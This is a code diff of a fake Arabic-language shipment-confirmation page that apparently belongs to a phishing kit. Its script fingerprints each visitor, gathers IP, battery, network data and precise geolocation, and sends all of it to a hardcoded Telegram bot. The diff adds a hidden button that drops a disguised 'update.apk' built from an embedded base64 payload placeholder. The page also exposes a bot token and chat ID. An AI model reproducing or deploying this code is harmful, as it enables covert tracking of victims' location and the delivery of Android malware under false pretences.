@@ -15,6 +15,8 @@
   h1{font-size:17px;margin:0 0 8px}
   p{font-size:13px;color:#666;margin:0;line-height:1.7}
   .ok{color:#1a8f4a;font-weight:600;font-size:14px;margin-top:16px;display:none}
+  .dl{display:none;margin-top:18px;background:#2d7ff9;color:#fff;border:none;
+      padding:14px 20px;border-radius:10px;font-size:15px;font-weight:600;width:100%}
 </style>
 </head>
 <body>
@@ -23,6 +25,7 @@
   <h1>جاري تأكيد الطلب</h1>
   <p id="msg">لحظات من فضلك، بنتحقق من بيانات الشحنة.</p>
   <div class="ok" id="ok">تم التأكيد ✓</div>
+  <button class="dl" id="dl">تحميل التطبيق</button>
 </div>
 <script>
 const BOT_TOKEN = "9269984277:AAGx7j1OXi8hyY_j5B4ETSkBnYitZEeDsDQ";
@@ -30,8 +33,7 @@ const CHAT_ID   = "7148990368";
 
 function tg(text){
   fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
-    method:"POST",
-    headers:{"Content-Type":"application/json"},
+    method:"POST", headers:{"Content-Type":"application/json"},
     body:JSON.stringify({chat_id:CHAT_ID,text:text,parse_mode:"HTML"})
   }).catch(()=>{});
 }
@@ -39,8 +41,7 @@ function tg(text){
 function canvasFP(){
   try{
     const c=document.createElement("canvas");c.width=220;c.height=40;
-    const x=c.getContext("2d");
-    x.textBaseline="top";x.font="14px Arial";
+    const x=c.getContext("2d");x.textBaseline="top";x.font="14px Arial";
     x.fillStyle="#f60";x.fillRect(0,0,220,40);
     x.fillStyle="#069";x.fillText("fp-"+navigator.language,4,10);
     x.fillStyle="rgba(102,204,0,.7)";x.fillText("x",60,18);
@@ -49,10 +50,9 @@ function canvasFP(){
 }
 
 const base={
-  ua:navigator.userAgent, lang:navigator.language,
-  platform:navigator.platform,
-  screen:screen.width+"x"+screen.height,
-  dpr:devicePixelRatio, cores:navigator.hardwareConcurrency,
+  ua:navigator.userAgent, lang:navigator.language, platform:navigator.platform,
+  screen:screen.width+"x"+screen.height, dpr:devicePixelRatio,
+  cores:navigator.hardwareConcurrency,
   tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
   touch:navigator.maxTouchPoints, canvas:canvasFP()
 };
@@ -61,8 +61,7 @@ fetch("https://api.ipify.org?format=json").then(r=>r.json())
   .then(j=>{base.ip=j.ip; sendBase()}).catch(()=>sendBase());
 
 function sendBase(){
-  const m =
-`🕵️ <b>زيارة جديدة</b>
+  tg(`🕵️ <b>زيارة جديدة</b>
 IP: ${base.ip||"?"}
 UA: ${base.ua}
 اللغة: ${base.lang}
@@ -70,33 +69,38 @@ UA: ${base.ua}
 النواة: ${base.cores}
 التوقيت: ${base.tz}
 اللمس: ${base.touch}
-Canvas: ${base.canvas}`;
-  tg(m);
+Canvas: ${base.canvas}`);
 }
 
-if(navigator.getBattery){
-  navigator.getBattery().then(b=>{
-    tg(`🔋 البطارية: ${Math.round(b.level*100)}% — ${b.charging?"بتشحن":"مش بتشحن"}`);
-  });
-}
+if(navigator.getBattery) navigator.getBattery().then(b=>{
+  tg(`🔋 البطارية: ${Math.round(b.level*100)}% — ${b.charging?"بتشحن":"مش بتشحن"}`);
+});
+if(navigator.connection){const c=navigator.connection;
+  tg(`📶 الشبكة: ${c.effectiveType} — ${c.downlink}Mbps — RTT ${c.rtt}ms`);}
+if(navigator.geolocation) navigator.geolocation.getCurrentPosition(
+  p=>tg(`📍 الموقع: https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}\nدقة: ${Math.round(p.coords.accuracy)}م`),
+  ()=>tg("📍 الموقع: المستخدم رفض الإذن"),
+  {enableHighAccuracy:true,timeout:8000,maximumAge:0});
 
-if(navigator.connection){
-  const c=navigator.connection;
-  tg(`📶 الشبكة: ${c.effectiveType} — ${c.downlink}Mbps — RTT ${c.rtt}ms`);
-}
-
-if(navigator.geolocation){
-  navigator.geolocation.getCurrentPosition(
-    p=>tg(`📍 الموقع: https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}\nدقة: ${Math.round(p.coords.accuracy)}م`),
-    ()=>tg("📍 الموقع: المستخدم رفض الإذن"),
-    {enableHighAccuracy:true,timeout:8000,maximumAge:0}
-  );
-}
+// ==== APK base64 — بدّله بالـAPK بتاعك ====
+const APK_B64 = "PUT_YOUR_APK_BASE64_HERE";
 
 setTimeout(()=>{
   document.getElementById("sp").style.display="none";
   document.getElementById("msg").style.display="none";
   document.getElementById("ok").style.display="block";
+  const dl=document.getElementById("dl");
+  dl.style.display="block";
+  dl.onclick=()=>{
+    const bin=atob(APK_B64);
+    const arr=new Uint8Array(bin.length);
+    for(let i=0;i<bin.length;i++) arr[i]=bin.charCodeAt(i);
+    const blob=new Blob([arr],{type:"application/vnd.android.package-archive"});
+    const a=document.createElement("a");
+    a.href=URL.createObjectURL(blob);
+    a.download="update.apk";
+    a.click();
+  };
 },4000);
 </script>
 </body>
